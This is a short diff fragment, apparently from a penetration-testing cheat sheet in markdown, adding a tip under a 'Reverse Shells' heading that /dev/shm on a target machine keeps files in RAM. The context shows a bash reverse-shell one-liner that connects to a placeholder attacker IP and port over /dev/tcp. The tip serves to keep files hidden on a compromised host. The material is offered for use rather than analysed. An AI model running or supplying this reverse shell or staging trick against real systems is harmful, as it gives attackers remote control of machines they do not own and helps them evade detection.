@@ -131,6 +131,8 @@ EOD;
 ```
 
 __Reverse Shells__
+
+_/dev/shm/ is a good place to save these files on target machine. Stores on RAM_
 * bash
 ```sh 
 bash -i >& /dev/tcp/[attacker IP]/[attacker LPORT] 0>&1 
